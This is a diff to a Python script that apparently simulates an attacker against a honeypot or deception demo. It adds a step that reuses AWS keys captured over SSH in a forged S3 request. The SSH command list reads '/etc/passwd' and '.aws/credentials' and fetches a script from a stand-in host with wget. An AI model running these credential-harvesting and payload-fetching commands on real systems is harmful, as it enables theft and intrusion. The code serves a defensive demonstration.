@@ -127,6 +127,9 @@ def phase_ssh(creds):
             print("  " + ln)
         if len(lines) > 14:
             print(f"  ... ({len(lines) - 14} more lines)")
+        seen[cmd] = "\n".join(lines)
+
+    seen = {}
 
     for cmd in ["whoami", "id", "uname -a", "lsblk", "dpkg -l | grep -i mysql", "cat /etc/passwd", "ls -la", "cat notes.txt",
                 "grep -ri aws .", "ls -la", "cat .aws/credentials", "sudo -l", "wget http://203.0.113.66/x.sh",
@@ -144,6 +147,29 @@ def phase_ssh(creds):
             continue
         run(cmd)
     c.close()
+    return seen.get("cat .aws/credentials", "")
+
+
+def phase_aws(creds_text: str):
+    """Use the stolen AWS keys 'from home': an S3 ListBuckets call signed with the planted key."""
+    say("\n[5b] Later, the stolen AWS keys are tried against the cloud", "b")
+    m = re.search(r"aws_access_key_id = (AKIA\w{16})", creds_text)
+    ep = re.search(r"endpoint_url = (\S+)", creds_text)
+    if not m:
+        say("  (no AWS keys captured)", "d")
+        return
+    url = ENGINE + "/aws/"  # endpoint_url in the stolen file; the demo container reaches it via the engine name
+    stamp = time.strftime("%Y%m%d")
+    auth = (f"AWS4-HMAC-SHA256 Credential={m.group(1)}/{stamp}/ap-south-1/s3/aws4_request, "
+            "SignedHeaders=host;x-amz-content-sha256;x-amz-date, Signature=" + "0" * 64)
+    try:
+        r = requests.get(url, headers={"Authorization": auth, "x-amz-date": time.strftime("%Y%m%dT%H%M%SZ"),
+                                       "x-amz-content-sha256": "UNSIGNED-PAYLOAD",
+                                       "User-Agent": "aws-cli/2.17.0 Python/3.12.6 Linux/6.8.0 exe/x86_64.kali"}, timeout=5)
+        say(f"  aws s3 ls --profile default  (endpoint {ep.group(1) if ep else 'aws'})  ->  HTTP {r.status_code} AccessDenied", "y")
+    except requests.exceptions.RequestException as e:
+        say(f"  aws call failed: {type(e).__name__}", "r")
+    pause(0.8)
 
 
 def phase_smb(creds):
@@ -257,9 +283,10 @@ if __name__ == "__main__":
     phase_recon(s)
     phase_login(s)
     creds = phase_loot(s)
-    phase_ssh(creds)
+    aws_text = phase_ssh(creds)
     phase_smb(creds)
     phase_payroll()
     if not args.skip_bait:
         phase_open_bait()
+        phase_aws(aws_text)
     phase_wait_block(args.auto_block)
